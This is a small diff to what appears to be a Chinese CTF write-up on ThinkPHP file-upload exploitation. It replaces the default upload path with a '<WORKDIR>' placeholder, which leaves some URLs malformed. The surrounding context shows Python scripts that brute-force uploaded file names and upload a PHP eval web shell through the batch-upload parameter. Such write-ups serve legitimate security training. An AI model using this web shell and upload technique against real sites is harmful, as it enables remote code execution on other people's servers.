@@ -708,7 +708,7 @@ Content-Type: image/jpeg
 
 前置知识点：
 
->   thinkPHP默认上传路径：`/home/index/upload`
+>   thinkPHP默认上传路径：`<WORKDIR>/upload`
 >
 >   thinkphp默认路由为pathinfo路径形式 →`http://网址/index.php/分组/控制器/操作方法`
 >
@@ -743,7 +743,7 @@ import time
 import requests
 
 # 获取正常上传后文件路径名
-url = "http://7bf59f19-55d2-4237-ba35-ccb808a150f1.node4.buuoj.cn:81/index.php/home/index/upload"
+url = "http://7bf59f19-55d2-4237-ba35-ccb808a150f1.node4.buuoj.cn:81/index.php<WORKDIR>/upload"
 file1 = {'file': open('D:\\1.txt', 'r')}
 file2 = {'file[]': open('D:\\1.txt', 'r')}
 file3 = {'file': open('D:\\1.txt', 'r')}
@@ -778,7 +778,7 @@ for i in dir:
 import requests
 import os
 session = requests.session()
-url = 'http://bfe57cc0-6949-4a5d-89b9-ec52e0ac2696.node4.buuoj.cn:81/index.php/home/index/upload'
+url = 'http://bfe57cc0-6949-4a5d-89b9-ec52e0ac2696.node4.buuoj.cn:81/index.php<WORKDIR>/upload'
 file1 = {'file': ('1.txt', '<?php eval($_GET["cmd"]);')}
 # upload()不传参时即是批量上传所以用[]
 file2 = {'file[]': ('1.php', '<?php eval($_GET["cmd"]);')}
